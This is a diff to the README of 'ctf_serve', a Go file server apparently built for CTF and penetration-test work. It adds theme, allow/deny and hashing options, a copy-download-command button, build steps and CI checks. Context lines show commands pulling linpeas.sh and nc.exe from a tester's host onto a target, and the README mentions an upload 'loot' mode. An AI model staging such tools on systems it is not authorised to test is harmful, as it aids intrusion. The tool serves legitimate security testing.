@@ -19,7 +19,7 @@ wget http://HOST:8080/linpeas.sh
 iwr http://HOST:8080/nc.exe -OutFile nc.exe     # PowerShell
 ```
 
-No install. No config files. Templates and icons are built in. Press Ctrl+C to stop.
+No install. No config files. The page, icons, and styles are built in. Press Ctrl+C to stop.
 
 ## Download
 
@@ -55,6 +55,13 @@ Then `chmod +x ctf_serve_*` on Linux/macOS.
 | `--no-banner` | off | Hide only the ASCII banner |
 | `-I, --interactive` | off | Ask for folder, IP, and port |
 | `--server-header` | none | Fake `Server:` header: `nginx`, `apache`, `traefik`, `iis`, or any text |
+| `--theme` | `dark` | Page look: `dark`, `light`, `auto` (follow the OS), `nginx`, `apache` |
+| `--show-hidden` | off | List and serve dotfiles (hidden by default) |
+| `--no-listing` | off | Do not list folders (404). Files still work by exact path |
+| `--allow GLOB` | none | Only serve files matching the glob, e.g. `--allow '*.sh'`. Repeat for more |
+| `--deny GLOB` | none | Never serve matching names or paths, e.g. `--deny '*.key'`. Wins over `--allow` |
+| `--hash-cache` | off | Remember file hashes in memory until the file changes |
+| `--hash-max-mb` | `1024` | Biggest file the hash button will read (`0` = no limit) |
 | `--tls` | off | Turn on HTTPS (post-quantum, see below) |
 | `--tls-port` | `8443` | HTTPS port |
 | `--tls-strict` | off | Only the strongest key exchange |
@@ -64,7 +71,19 @@ Then `chmod +x ctf_serve_*` on Linux/macOS.
 
 You can also set `CTF_SERVE_DIR`, `CTF_SERVE_BIND`, and `CTF_SERVE_PORT`. Flags win.
 
-**Safe by default:** links that point outside the shared folder are not followed, `../` tricks are blocked, and listing pages send security headers.
+## The web page
+
+The default page is dark, clean, and works on a phone. It also works with JavaScript turned off (plain links). With JavaScript on you get:
+
+- **Sort** by name, size, or date, and a **filter** box.
+- **Copy** button on each file. Pick `curl`, `wget`, `PowerShell`, or `certutil` at the top and it copies a ready download command that uses the address your browser used.
+- **Hash** link on each file. It shows the SHA-256 (or SHA-512, SHA-1, MD5) without downloading. Without JavaScript the link opens the same answer as plain text. Try it from a shell too: `curl 'http://HOST:8080/file.bin?hash=sha256'` prints `HASH  file.bin`, like `sha256sum`.
+
+`--theme nginx` and `--theme apache` copy the real autoindex pages of those servers. If you set `--server-header nginx` or `apache`, the matching page is picked for you, unless you pass `--theme`.
+
+Interrupted downloads resume: `curl -C - -O URL` and `wget -c URL` both work (range requests, `If-Range`, `ETag`).
+
+**Safe by default:** links that point outside the shared folder are not followed, `../` tricks are blocked, dotfiles (`.git`, `.env`, ...) are hidden, and listing pages send a strict Content-Security-Policy and other security headers. The page script is tiny TypeScript with no libraries and no inline code.
 
 ## Upload mode ("loot")
 
@@ -134,6 +153,9 @@ You need Go 1.26+ (and `make`, optionally).
 
 ```bash
 make test       # vet + tests
+make frontend   # rebuild the embedded CSS/JS from frontend/ (needs Node 22+)
+make sizecheck  # build Linux binaries, fail over 15 MB
+make fuzz       # fuzz path and range handling
 make all        # every platform, normal build, into bin/
 make loot       # upload build for this machine
 ```
@@ -145,7 +167,9 @@ CGO_ENABLED=0 go build -trimpath -ldflags "-s -w" -o ctf_serve ./cmd/ctf_serve
 CGO_ENABLED=0 go build -trimpath -tags loot -ldflags "-s -w" -o ctf_serve_loot ./cmd/ctf_serve
 ```
 
-Every pull request runs `go vet`, tests, `staticcheck`, `gosec`, and `govulncheck`.
+The compiled page assets are committed in `web/assets/`, so a plain `go build` needs no Node. Edit `frontend/src/` and run `make frontend` to change them (CI fails if they are out of date).
+
+Every pull request runs `go vet`, tests, `staticcheck`, `gosec`, `govulncheck`, short fuzzing runs, the frontend checks (`tsc --strict`, ESLint with security rules, `npm audit`), and a **15 MB binary size limit**.
 
 ## Contributing
 
